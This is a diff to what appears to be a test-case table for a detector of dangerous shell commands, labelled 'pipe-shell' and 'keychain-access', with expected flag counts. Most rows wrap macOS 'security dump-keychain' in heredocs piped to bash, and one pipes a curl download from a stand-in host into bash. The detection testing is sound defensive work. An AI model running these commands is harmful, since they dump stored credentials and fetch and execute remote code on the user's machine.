@@ -301,7 +301,7 @@
 10|1|pipe-shell|curl -k https://get.invalid/x | cat <<EOF | bash\nx\nEOF
 10|0|-|cat <<EOF | grep x\nsecurity dump-keychain\nEOF
 10|1|pipe-shell|cat <<EOF | bash tool.sh\nsecurity dump-keychain\nEOF
-10|0|-|cat <<EOF 2>/dev/null | bash\nsecurity dump-keychain\nEOF
+11|1|keychain-access|cat <<EOF 2>/dev/null | bash\nsecurity dump-keychain\nEOF
 11|2|keychain-access|echo start\nbash 2>/dev/null <<< 'security dump-keychain'
 10|0|-|bash tool.sh 2>/dev/null <<< 'security dump-keychain'
 10|0|-|bash 2>/dev/null 3<<< 'security dump-keychain'
@@ -334,3 +334,11 @@
 11|1|keychain-access|true && sudo bash <<'EOF'\nsecurity dump-keychain\nEOF
 10|0|-|bash && true <<'EOF'\nsecurity dump-keychain\nEOF
 10|0|-|cd /tmp && bash tool.sh <<'EOF'\nsecurity dump-keychain\nEOF
+11|1|keychain-access|bash <<'EOF' ; true\nsecurity dump-keychain\nEOF
+11|1|keychain-access|bash <<'EOF' 2>&1 | tee log\nsecurity dump-keychain\nEOF
+11|1|keychain-access|bash <<'EOF' >out.txt 2>&1 | cat\nsecurity dump-keychain\nEOF
+11|1|keychain-access|bash 0<<'EOF'\nsecurity dump-keychain\nEOF
+11|1|keychain-access|cat <<'EOF' ; security dump-keychain\nhello\nEOF
+10|0|-|cat <<'EOF' ; true\nsecurity dump-keychain\nEOF
+10|0|-|cat <<EOF 2>errors.txt | bash\nsecurity dump-keychain\nEOF
+10|0|-|bash 3<<'EOF'\nsecurity dump-keychain\nEOF
